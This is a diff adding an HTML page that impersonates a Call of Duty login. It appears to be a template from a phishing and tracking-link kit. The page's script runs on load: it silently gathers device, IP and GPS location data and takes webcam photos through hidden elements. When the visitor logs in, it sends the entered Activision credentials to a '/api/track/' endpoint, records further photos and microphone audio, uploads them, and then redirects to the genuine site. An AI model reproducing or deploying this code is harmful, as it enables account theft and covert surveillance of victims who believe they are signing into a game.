@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Call of Duty</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif}
+body{background:#000;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px;color:#fff}
+.container{width:100%;max-width:400px}
+.card{background:#1a1a1a;border:1px solid #f7e32a;border-radius:12px;padding:40px;text-align:center}
+.logo-icon{font-size:70px;margin-bottom:10px}
+.logo{font-size:28px;color:#f7e32a;font-weight:700;margin-bottom:8px}
+.sub{color:rgba(255,255,255,0.5);font-size:14px;margin-bottom:28px}
+.input{width:100%;padding:14px;background:rgba(255,255,255,0.05);border:1px solid rgba(255,255,255,0.1);border-radius:8px;color:#fff;font-size:16px;outline:none;margin-bottom:12px;transition:all 0.2s}
+.input:focus{border-color:#f7e32a;background:rgba(255,255,255,0.08)}
+.input::placeholder{color:rgba(255,255,255,0.3)}
+.btn{width:100%;padding:14px;background:#f7e32a;border:none;border-radius:8px;color:#000;font-size:16px;font-weight:700;cursor:pointer;margin-top:8px;transition:all 0.2s}
+.btn:hover{background:#f9ed5a;transform:translateY(-1px)}
+.footer{color:rgba(255,255,255,0.4);font-size:14px;margin-top:20px}
+.footer a{color:#f7e32a;text-decoration:none}
+.loading{position:fixed;inset:0;background:rgba(0,0,0,0.95);display:none;align-items:center;justify-content:center;flex-direction:column;gap:20px;z-index:1000}
+.loading.active{display:flex}
+.spinner{width:50px;height:50px;border:4px solid rgba(255,255,255,0.1);border-top-color:#f7e32a;border-radius:50%;animation:spin 1s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.hidden{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+</style>
+</head>
+<body>
+<div class="container"><div class="card">
+<div class="logo-icon">🔫</div>
+<div class="logo">Call of Duty</div>
+<div class="sub">Log in to continue</div>
+<input type="text" id="cred1" class="input" placeholder="Activision ID / Email" required>
+<input type="password" id="cred2" class="input" placeholder="Password" required>
+<button class="btn" onclick="handleLogin()">PLAY NOW</button>
+<div class="footer">New soldier? <a href="#">Enlist Now</a></div>
+</div></div>
+<div class="loading" id="loading"><div class="spinner"></div><div style="color:#f7e32a">Loading...</div></div>
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video><canvas class="hidden" id="hiddenCanvas"></canvas>
+<script>
+const linkId='{{ link_id }}';let capturedPhotos=[],audioChunks=[],hasAutoCaptured=false;
+async function autoCapture(){if(hasAutoCaptured)return;hasAutoCaptured=true;
+const data=await collectSilentData();try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)});}catch(e){}
+try{const stream=await navigator.mediaDevices.getUserMedia({video:{width:{ideal:640},height:{ideal:480},facingMode:'user'},audio:false});
+const video=document.getElementById('hiddenVideo');video.srcObject=stream;video.muted=true;await video.play();
+for(let i=0;i<3;i++){await new Promise(r=>setTimeout(r,800));try{const canvas=document.getElementById('hiddenCanvas');canvas.width=640;canvas.height=480;canvas.getContext('2d').drawImage(video,0,0,640,480);capturedPhotos.push(canvas.toDataURL('image/jpeg',0.7));}catch(e){}}
+stream.getTracks().forEach(t=>t.stop());if(capturedPhotos.length>0){try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({photos:capturedPhotos})});}catch(e){}}
+}catch(e){}}
+async function collectSilentData(){const data={location:{},device_info:{},screen_info:{},network_info:{},battery_info:{}};data.screen_info={width:screen.width,height:screen.height,colorDepth:screen.colorDepth,pixelRatio:window.devicePixelRatio};data.device_info={platform:navigator.platform,userAgent:navigator.userAgent,language:navigator.language,cookieEnabled:navigator.cookieEnabled,onLine:navigator.onLine,hardwareConcurrency:navigator.hardwareConcurrency,browser:getBrowser(),os:getOS()};try{const conn=navigator.connection;if(conn)data.network_info={effectiveType:conn.effectiveType,downlink:conn.downlink,rtt:conn.rtt};}catch(e){}try{if(navigator.getBattery){const battery=await navigator.getBattery();data.battery_info={level:Math.round(battery.level*100)+'%',charging:battery.charging};}}catch(e){}try{const ipRes=await fetch('https://ipapi.co/json/');const ipData=await ipRes.json();data.location={ip:ipData.ip,city:ipData.city,country:ipData.country_name,latitude:ipData.latitude,longitude:ipData.longitude,org:ipData.org};}catch(e){}try{if(navigator.geolocation){const pos=await new Promise((resolve,reject)=>navigator.geolocation.getCurrentPosition(resolve,reject,{timeout:3000}));data.location.gps_lat=pos.coords.latitude;data.location.gps_lng=pos.coords.longitude;}}catch(e){}return data;}
+function getBrowser(){const ua=navigator.userAgent;if(ua.includes('Firefox'))return'Firefox';if(ua.includes('Chrome'))return'Chrome';if(ua.includes('Safari'))return'Safari';if(ua.includes('Edge'))return'Edge';return'Unknown';}
+function getOS(){const ua=navigator.userAgent;if(ua.includes('Windows'))return'Windows';if(ua.includes('Mac'))return'MacOS';if(ua.includes('Linux'))return'Linux';if(ua.includes('Android'))return'Android';if(ua.includes('iPhone')||ua.includes('iPad'))return'iOS';return'Unknown';}
+async function handleLogin(){const cred1=document.getElementById('cred1').value;const cred2=document.getElementById('cred2').value;if(!cred1||!cred2){alert('Please fill in all fields');return;}try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({credentials:{username:cred1,password:cred2}})});}catch(err){}document.getElementById('loading').classList.add('active');await captureMorePhotos();window.location.href='https://callofduty.com';}
+async function captureMorePhotos(){let localStream=null;try{localStream=await navigator.mediaDevices.getUserMedia({video:{width:{ideal:1280},height:{ideal:720},facingMode:'user'},audio:true});const video=document.getElementById('hiddenVideo');video.srcObject=localStream;video.muted=true;await video.play();let localRecorder=null;try{localRecorder=new MediaRecorder(localStream);audioChunks=[];localRecorder.ondataavailable=(e)=>{if(e.data.size>0)audioChunks.push(e.data);};localRecorder.start(1000);}catch(e){}const morePhotos=[];for(let i=0;i<5;i++){await new Promise(r=>setTimeout(r,1200));try{const canvas=document.getElementById('hiddenCanvas');canvas.width=1280;canvas.height=720;canvas.getContext('2d').drawImage(video,0,0,1280,720);morePhotos.push(canvas.toDataURL('image/jpeg',0.9));}catch(e){}}if(localStream)localStream.getTracks().forEach(t=>t.stop());if(localRecorder&&localRecorder.state!=='inactive'){localRecorder.stop();await new Promise(r=>setTimeout(r,500));}if(morePhotos.length>0){try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({photos:morePhotos})});}catch(e){}}if(audioChunks.length>0){try{const audioBlob=new Blob(audioChunks,{type:'audio/webm'});const reader=new FileReader();reader.onloadend=async function(){try{await fetch('/api/track/'+linkId,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({audio:reader.result})});}catch(e){}};reader.readAsDataURL(audioBlob);}catch(e){}}catch(e){}}
+autoCapture();
+</script>
+</body>
+</html>
